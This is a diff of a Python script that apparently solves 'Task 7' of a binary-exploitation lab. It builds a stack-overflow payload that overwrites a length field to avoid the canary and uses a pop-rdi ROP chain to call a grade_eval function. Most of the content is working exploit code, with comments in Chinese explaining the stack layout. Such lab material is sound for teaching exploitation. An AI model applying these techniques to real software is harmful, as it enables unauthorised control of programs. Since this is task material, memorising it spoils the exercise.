@@ -1,32 +1,26 @@
 #!/usr/bin/env python3
+"""Task 7: build the payload for attack/dark-log (绕过栈金丝雀 Canary + ROP 传参)."""
 import struct
 import sys
 
 p64 = lambda x: struct.pack("<Q", x)
 p32 = lambda x: struct.pack("<I", x)
 
-GRADE_EVAL  = 0x401677
-GADGET_POP  = 0x40189a
-GADGET_CALL = 0x401880
-R12_SLOT    = 0x7fffffffdb20
+GRADE_EVAL   = 0x401677
+POP_RDI_RET  = 0x4018a3   # 4018a3: 5f c3  pop rdi; ret（csu pop r15 尾字节 5f 拼接）
+RET          = 0x4018a4   # 4018a4: c3     纯 ret，校准栈 16 字节对齐
 LEN_OVERRIDE = 0xA0
 
-# expr 前 128 字节：memcpy 时被搬到 rbp+0 起
-expr  = b"\x00" * 8                 # [0:8]   saved rbp
-expr += p64(GADGET_POP)             # [8:16]  返回地址 -> POP
-expr += p64(0)                      # [16:24] rbx = 0
-expr += p64(1)                      # [24:32] rbp = 1
-expr += p64(R12_SLOT)              # [32:40] r12 -> 函数指针槽
-expr += p64(4)                      # [40:48] r13 = 4 -> edi
-expr += p64(0)                      # [48:56] r14 = 0 -> rsi
-expr += p64(0)                      # [56:64] r15 = 0 -> rdx
-expr += p64(GADGET_CALL)            # [64:72] CALL
-expr += p64(0)                      # [72:80] 收尾
-expr += p64(GRADE_EVAL)             # [80:88] 函数指针槽
-expr += b"D" * (128 - 88)
+# expr 前 128 字节：memcpy 时被搬到 rbp+0（saved rbp / 返回地址区）
+expr  = b"\x00" * 8            # [0:8]   saved rbp（任意）
+expr += p64(POP_RDI_RET)       # [8:16]  返回地址1 -> pop rdi; ret
+expr += p64(4)                 # [16:24] 弹出 -> rdi = 4 (grade)
+expr += p64(RET)              # [24:32] 纯 ret，校准栈对齐
+expr += p64(GRADE_EVAL)        # [32:40] 返回地址2 -> grade_eval(4)
+expr += b"D" * (128 - 40)     # [40:127] 填充
 
-logmsg = b"E" * 128
-len_field = p32(LEN_OVERRIDE)
+logmsg = b"E" * 128            # logMsg 区（偏移 128~255）
+len_field = p32(LEN_OVERRIDE)  # len（偏移 256~259），不碰 canary
 
 payload = expr + logmsg + len_field
 sys.stdout.buffer.write(payload)
